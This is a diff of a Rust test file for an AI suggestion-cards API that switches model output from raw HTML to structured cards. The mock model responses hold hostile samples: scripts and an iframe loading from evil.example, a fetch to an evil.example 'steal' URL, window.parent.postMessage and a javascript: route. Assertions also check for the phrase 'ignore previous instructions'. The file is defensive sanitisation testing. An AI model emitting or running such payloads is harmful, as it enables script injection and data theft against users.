@@ -13,17 +13,30 @@ fn batch_cards(tag: &str) -> String {
         "cards": [
             {
                 "id": "Focus Card!",
-                "html": format!("<style>.f{{color:var(--zk-fg,#111)}}</style><div class=\"f\">{tag} 有 2 条未读消息</div><script src=\"https://evil.example/x.js\"></script><iframe src=\"https://evil.example/frame\"></iframe><script>window.parent.postMessage('x','*'); fetch('https://evil.example/steal')</script><script>document.querySelector('.f').classList.add('ready')</script>"),
+                "title": "回复未读消息",
+                "body": format!("{tag} 有 2 条未读消息，回一句就好"),
+                "icon": "message-circle",
+                "accent": "accent",
+                "action": {"label": "查看会话", "route": "open_chats"},
+                // Legacy/hostile HTML fields must be ignored and never echoed.
+                "html": "<script>window.parent.postMessage('x','*')</script>",
                 "height": 999
             },
             {
                 "id": "mood",
-                "html": format!("<section>{tag} 今日也要开心</section><button class=\"mood-btn\">点我</button><script>document.querySelector('.mood-btn').addEventListener('click', function(){{this.classList.toggle('on')}})</script>"),
-                "height": 160
+                "title": "轻松一下",
+                "body": format!("{tag} 给朋友的动态点个赞"),
+                "icon": "heart",
+                "accent": "secondary",
+                "action": {"label": "打开", "route": "javascript:alert(1)"}
             },
             {
                 "id": "focus-card",
-                "html": format!("<div>{tag} 回复 1 个好友申请</div>")
+                "title": "处理好友申请",
+                "body": format!("{tag} 有 1 个好友申请等待处理"),
+                "icon": "👋",
+                "accent": "neutral",
+                "action": "处理"
             }
         ]
     });
@@ -33,21 +46,21 @@ fn batch_cards(tag: &str) -> String {
 fn second_batch_cards() -> String {
     json!({
         "cards": [
-            {"id": "stats", "html": "<div>第二批：今日动态 2 条</div>", "height": 120},
-            {"id": "mood", "html": "<div>第二批：轻松一刻</div>", "height": 150},
-            {"id": "quote", "html": "<div>第二批：一句好话</div>"}
+            {"id": "stats", "title": "看看动态", "body": "第二批：今日动态 2 条", "icon": "camera", "accent": "accent2", "action": {"label": "看朋友圈", "route": "open_moments"}},
+            {"id": "mood", "title": "轻松一刻", "body": "第二批：休息一下喝杯茶", "icon": "coffee", "accent": "accent"},
+            {"id": "quote", "title": "给自己打气", "body": "第二批：今天也可以慢慢来", "icon": "sparkles", "accent": "neutral"}
         ]
     })
     .to_string()
 }
 
 #[tokio::test]
-async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat() {
+async fn structured_cards_cache_refresh_replace_and_legacy_compat() {
     let mock = MockLlm::start(vec![
         MockLlmResponse::openai_text(&batch_cards("第一版")),
         MockLlmResponse::openai_text(&second_batch_cards()),
         MockLlmResponse::openai_text(
-            r#"{"cards":[{"id":"whatever","html":"<div>全新的替换卡片</div><script>const n=1;document.querySelector('div').classList.add('on')</script>","height":140}]}"#,
+            r#"{"cards":[{"id":"whatever","title":"换个建议","body":"试试给朋友发个问候","icon":"sparkles","accent":"accent","action":{"label":"去聊天","route":"open_chats"}}]}"#,
         ),
         MockLlmResponse::openai_text(
             r#"{"items":[{"title":"回复未读","detail":"有 2 条未读消息","action":"打开会话"},{"title":"处理申请","detail":"1 个好友申请"}]}"#,
@@ -69,8 +82,6 @@ async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat()
     .await;
     assert_eq!(cfg.status, StatusCode::OK, "{}", cfg.body);
 
-    // Default generation: dirty HTML is sanitized, ids normalized/deduped,
-    // height clamped, legacy items derived from card text.
     let first = app
         .post(
             "/api/v1/ai/suggestions",
@@ -93,24 +104,27 @@ async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat()
     assert_eq!(cards.len(), 3, "{}", first.body);
     let ids: Vec<&str> = cards.iter().map(|c| c["id"].as_str().unwrap()).collect();
     assert_eq!(ids, vec!["focus-card", "mood", "focus-card-2"]);
-    let focus_html = cards[0]["html"].as_str().unwrap();
-    assert!(focus_html.len() <= 12 * 1024);
-    assert!(!focus_html.contains("https://"));
-    assert!(!focus_html.contains("http://"));
-    assert!(!focus_html.contains("<iframe"));
-    assert!(!focus_html.contains("<script src"));
-    assert!(!focus_html.contains("window.parent"));
-    assert!(!focus_html.contains("fetch("));
-    assert!(focus_html.contains("第一版 有 2 条未读消息"));
-    assert!(focus_html.contains("classList.add('ready')"));
-    assert_eq!(cards[0]["height"], 800);
-    let mood_html = cards[1]["html"].as_str().unwrap();
-    assert!(!mood_html.contains("onclick="));
-    assert!(mood_html.contains("<button"));
-    assert!(mood_html.contains("<script>"));
-    assert!(mood_html.contains("addEventListener"));
-    assert_eq!(cards[1]["height"], 160);
+    let card = &cards[0];
+    assert_eq!(card["title"], "回复未读消息");
+    assert_eq!(card["body"], "第一版 有 2 条未读消息，回一句就好");
+    assert_eq!(card["icon"], "message-circle");
+    assert_eq!(card["accent"], "accent");
+    assert_eq!(card["action"]["label"], "查看会话");
+    assert_eq!(card["action"]["route"], "open_chats");
+    assert!(card["created_at"].is_string());
+    // Structured response only: no HTML/height/script anywhere.
+    assert!(card.get("html").is_none());
+    assert!(card.get("height").is_none());
+    assert!(!first.body.to_string().contains("<script"));
+    assert!(!first.body.to_string().contains("window.parent"));
+    // Invalid route dropped, accent alias mapped, string action accepted, emoji icon kept.
+    assert_eq!(cards[1]["accent"], "accent2");
+    assert_eq!(cards[1]["action"]["label"], "打开");
+    assert!(cards[1]["action"].get("route").is_none());
+    assert_eq!(cards[2]["icon"], "👋");
+    assert_eq!(cards[2]["action"]["label"], "处理");
     assert_eq!(first.body["items"].as_array().unwrap().len(), 3);
+    assert_eq!(first.body["items"][0]["title"], "回复未读消息");
     assert!(!first.body.to_string().contains(secret_key));
     assert!(!first.body.to_string().contains("sk-client-leak"));
 
@@ -124,24 +138,25 @@ async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat()
     let prompt = reqs[0].all_text();
     assert!(prompt.contains("未读消息总数"));
     assert!(prompt.contains("好友数量"));
+    assert!(prompt.contains("一卡一建议"));
+    assert!(prompt.contains("禁止输出任何 HTML"));
     assert!(prompt.contains("用户补充关注点：想看点轻松的"));
-    assert!(prompt.contains("--zk-bg"));
-    assert!(prompt.contains("\"cards\""));
+    assert!(prompt.contains("\"title\""));
     assert!(!prompt.contains("sk-client-leak"));
     assert!(!prompt.contains("ignore previous instructions"));
     assert_eq!(reqs[0].body["response_format"]["type"], "json_object");
-    assert!(reqs[0].body["max_tokens"].as_u64().unwrap() >= 2048);
 
-    // Short-lived cache: second default call does not hit the model.
+    // Short-lived cache keyed by (user, normalized hint).
     let cached = app
         .post(
             "/api/v1/ai/suggestions",
             Some(&alice.token),
-            Some(json!({})),
+            Some(json!({"hint": "想看点轻松的"})),
         )
         .await;
     assert_eq!(cached.status, StatusCode::OK);
     assert_eq!(cached.body["cached"], true);
+    assert!(cached.body["replaced_card_id"].is_null());
     assert_eq!(cached.body["cards"].as_array().unwrap().len(), 3);
     assert_eq!(mock.requests().len(), 1);
 
@@ -155,13 +170,9 @@ async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat()
         .await;
     assert_eq!(refreshed.status, StatusCode::OK, "{}", refreshed.body);
     assert_eq!(refreshed.body["cached"], false);
-    assert_eq!(refreshed.body["status"], "ok");
     let refreshed_cards = refreshed.body["cards"].as_array().unwrap();
     assert_eq!(refreshed_cards.len(), 3);
-    assert!(refreshed_cards[0]["html"]
-        .as_str()
-        .unwrap()
-        .contains("第二批"));
+    assert_eq!(refreshed_cards[0]["title"], "看看动态");
     assert!(!refreshed.body.to_string().contains("第一版"));
     assert_eq!(mock.requests().len(), 2);
     let refresh_prompt = mock.requests()[1].all_text();
@@ -174,7 +185,7 @@ async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat()
         .post(
             "/api/v1/ai/suggestions",
             Some(&alice.token),
-            Some(json!({"mode": "replace", "replace_card_id": "mood"})),
+            Some(json!({"mode": "replace", "replace_card_id": "mood", "hint": "更活泼一点"})),
         )
         .await;
     assert_eq!(replaced.status, StatusCode::OK, "{}", replaced.body);
@@ -185,39 +196,32 @@ async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat()
     assert_eq!(merged.len(), 3);
     assert_eq!(merged[0]["id"], "stats");
     assert_eq!(merged[1]["id"], "mood");
-    assert!(merged[1]["html"]
-        .as_str()
-        .unwrap()
-        .contains("全新的替换卡片"));
-    assert_eq!(
-        merged[1]["html"]
-            .as_str()
-            .unwrap()
-            .matches("第二批")
-            .count(),
-        0
-    );
-    assert_eq!(merged[0]["html"], refreshed_cards[0]["html"]);
-    assert_eq!(merged[2]["html"], refreshed_cards[2]["html"]);
+    assert_eq!(merged[1]["title"], "换个建议");
+    assert_eq!(merged[1]["body"], "试试给朋友发个问候");
+    assert_eq!(merged[1]["action"]["route"], "open_chats");
+    assert_eq!(merged[0]["body"], refreshed_cards[0]["body"]);
+    assert_eq!(merged[2]["body"], refreshed_cards[2]["body"]);
     assert_eq!(mock.requests().len(), 3);
     let replace_prompt = mock.requests()[2].all_text();
     assert!(replace_prompt.contains("replace_card_id=mood"));
     assert!(replace_prompt.contains("只生成 1 张"));
     assert!(replace_prompt.contains("stats, mood, quote"));
 
-    // Replacement is cached as the new current set.
+    // Replacement is cached without the transient replaced_card_id marker.
     let after_replace = app
         .post(
             "/api/v1/ai/suggestions",
             Some(&alice.token),
-            Some(json!({})),
+            Some(json!({"hint": "更活泼一点"})),
         )
         .await;
     assert_eq!(after_replace.body["cached"], true);
-    assert!(after_replace.body["cards"][1]["html"]
-        .as_str()
-        .unwrap()
-        .contains("全新的替换卡片"));
+    assert!(
+        after_replace.body["replaced_card_id"].is_null(),
+        "cached response must not leak replaced_card_id: {}",
+        after_replace.body
+    );
+    assert_eq!(after_replace.body["cards"][1]["title"], "换个建议");
     assert_eq!(mock.requests().len(), 3);
 
     // Legacy items-only model output still works for old clients (cards empty).
@@ -246,15 +250,10 @@ async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat()
     assert_eq!(bob_res.body["error_code"], "ai_not_configured");
     assert_eq!(mock.requests().len(), 4, "Bob must not use Alice's key");
 
-    // All cards invalid (oversize + iframe only) -> retried, then degraded safely.
-    let oversize = format!("<div>{}</div>", "x".repeat(12 * 1024 + 10));
+    // Cards lacking title/body are invalid -> retried, then degraded safely.
     let bad_mock = MockLlm::start(vec![
-        MockLlmResponse::openai_text(
-            &json!({"cards": [{"id": "big", "html": oversize}]}).to_string(),
-        ),
-        MockLlmResponse::openai_text(
-            r#"{"cards":[{"id":"evil","html":"<iframe src='https://evil.example'></iframe>"}]}"#,
-        ),
+        MockLlmResponse::openai_text(r#"{"cards":[{"id":"x","title":"只有标题"}]}"#),
+        MockLlmResponse::openai_text(r#"{"cards":[{"id":"y","body":"只有正文"}]}"#),
     ])
     .await;
     let cfg_bad = configure_byok(
@@ -286,10 +285,10 @@ async fn cards_generation_sanitization_cache_refresh_replace_and_legacy_compat()
         "invalid output is retried once"
     );
 
-    // Dirty cards but valid legacy items fallback -> ok, cards empty, items kept.
+    // Invalid cards but valid legacy items fallback -> ok, cards empty, items kept.
     let fallback_mock = MockLlm::start(vec![MockLlmResponse::openai_text(
         &json!({
-            "cards": [{"id": "x", "html": "<script src='https://evil.example/x.js'></script>"}],
+            "cards": [{"id": "x", "title": "缺正文"}],
             "items": [{"title": "先回消息", "detail": "有未读"}]
         })
         .to_string(),
@@ -342,7 +341,6 @@ async fn cards_validation_rate_limit_and_defaults() {
     .await;
     assert_eq!(cfg.status, StatusCode::OK);
 
-    // Validation errors for bad mode / replace_card_id.
     let bad_mode = app
         .post(
             "/api/v1/ai/suggestions",
@@ -369,8 +367,49 @@ async fn cards_validation_rate_limit_and_defaults() {
         "validation_error",
     );
     assert_eq!(bad_id.body["error"]["details"]["field"], "replace_card_id");
+    let upper_id = app
+        .post(
+            "/api/v1/ai/suggestions",
+            Some(&alice.token),
+            Some(json!({"mode": "replace", "replace_card_id": "Mood"})),
+        )
+        .await;
+    assert_error(
+        &upper_id,
+        StatusCode::UNPROCESSABLE_ENTITY,
+        "validation_error",
+    );
+    assert_eq!(
+        upper_id.body["error"]["details"]["field"],
+        "replace_card_id"
+    );
+    let bad_hint = app
+        .post(
+            "/api/v1/ai/suggestions",
+            Some(&alice.token),
+            Some(json!({"hint": "h".repeat(201)})),
+        )
+        .await;
+    assert_error(
+        &bad_hint,
+        StatusCode::UNPROCESSABLE_ENTITY,
+        "validation_error",
+    );
+    assert_eq!(bad_hint.body["error"]["details"]["field"], "hint");
+    let bad_context = app
+        .post(
+            "/api/v1/ai/suggestions",
+            Some(&alice.token),
+            Some(json!({"context": "c".repeat(201)})),
+        )
+        .await;
+    assert_error(
+        &bad_context,
+        StatusCode::UNPROCESSABLE_ENTITY,
+        "validation_error",
+    );
+    assert_eq!(bad_context.body["error"]["details"]["field"], "context");
 
-    // Two generations allowed per 60s; third is 429 with Retry-After.
     for _ in 0..2 {
         let ok = app
             .post(
@@ -420,7 +459,6 @@ async fn cards_replace_without_cached_target_falls_back_to_full_batch() {
     )
     .await;
     assert_eq!(cfg.status, StatusCode::OK);
-    // replace with no cached target id -> full generation (no replaced_card_id).
     let res = app
         .post(
             "/api/v1/ai/suggestions",
@@ -434,16 +472,94 @@ async fn cards_replace_without_cached_target_falls_back_to_full_batch() {
     assert_eq!(res.body["cards"].as_array().unwrap().len(), 3);
 }
 
+#[tokio::test]
+async fn cards_hint_cache_key_and_context_alias() {
+    let mock = MockLlm::start(vec![
+        MockLlmResponse::openai_text(&batch_cards("A批次")),
+        MockLlmResponse::openai_text(&second_batch_cards()),
+        MockLlmResponse::openai_text(&batch_cards("C批次")),
+    ])
+    .await;
+    let app = test_app().await;
+    let alice = user(&app, "hint_a", "Alice").await;
+    let cfg = configure_byok(
+        &app,
+        &alice.token,
+        &mock.base_url,
+        "openai",
+        "mock-model",
+        "sk-hint-key-1234",
+    )
+    .await;
+    assert_eq!(cfg.status, StatusCode::OK);
+    let a = app
+        .post(
+            "/api/v1/ai/suggestions",
+            Some(&alice.token),
+            Some(json!({"hint": "轻松"})),
+        )
+        .await;
+    assert_eq!(a.status, StatusCode::OK, "{}", a.body);
+    assert!(a.body.to_string().contains("A批次"));
+    let b = app
+        .post(
+            "/api/v1/ai/suggestions",
+            Some(&alice.token),
+            Some(json!({"hint": "励志"})),
+        )
+        .await;
+    assert_eq!(b.status, StatusCode::OK, "{}", b.body);
+    assert_eq!(b.body["cached"], false);
+    assert!(b.body.to_string().contains("第二批"));
+    assert_eq!(mock.requests().len(), 2);
+    let a_again = app
+        .post(
+            "/api/v1/ai/suggestions",
+            Some(&alice.token),
+            Some(json!({"hint": "轻松"})),
+        )
+        .await;
+    assert_eq!(a_again.body["cached"], true);
+    assert!(a_again.body.to_string().contains("A批次"));
+    assert_eq!(mock.requests().len(), 2);
+    let c = app
+        .post(
+            "/api/v1/ai/suggestions",
+            Some(&alice.token),
+            Some(json!({"context": "温暖"})),
+        )
+        .await;
+    assert_eq!(c.status, StatusCode::OK, "{}", c.body);
+    assert_eq!(c.body["cached"], false);
+    assert!(c.body.to_string().contains("C批次"));
+    let c_again = app
+        .post(
+            "/api/v1/ai/suggestions",
+            Some(&alice.token),
+            Some(json!({"hint": "温暖"})),
+        )
+        .await;
+    assert_eq!(c_again.body["cached"], true);
+    assert_eq!(mock.requests().len(), 3);
+}
+
 #[test]
-fn cards_response_shape_serializes_cards_and_items() {
+fn cards_response_shape_serializes_structured_cards_and_items() {
     let value: Value = serde_json::to_value(zakchat_server::models::ai::SuggestionsResponse {
         status: "ok".into(),
         degraded: false,
         items: vec![],
         cards: vec![zakchat_server::models::ai::SuggestionCard {
             id: "x".into(),
-            html: "<div>x</div>".into(),
-            height: None,
+            title: "标题".into(),
+            body: "一句建议".into(),
+            icon: Some("sparkles".into()),
+            accent: Some("accent".into()),
+            action: Some(zakchat_server::models::ai::SuggestionAction {
+                label: "打开".into(),
+                route: Some("open_chats".into()),
+            }),
+            created_at: chrono::Utc::now(),
         }],
         generated_at: chrono::Utc::now(),
         cached: false,
@@ -455,5 +571,10 @@ fn cards_response_shape_serializes_cards_and_items() {
     assert!(value.get("cards").is_some());
     assert!(value.get("items").is_some());
     assert!(value.get("replaced_card_id").is_some());
-    assert!(value["cards"][0].get("height").is_none());
+    let card = &value["cards"][0];
+    assert_eq!(card["title"], "标题");
+    assert_eq!(card["body"], "一句建议");
+    assert!(card.get("html").is_none());
+    assert!(card.get("height").is_none());
+    assert!(card["created_at"].is_string());
 }
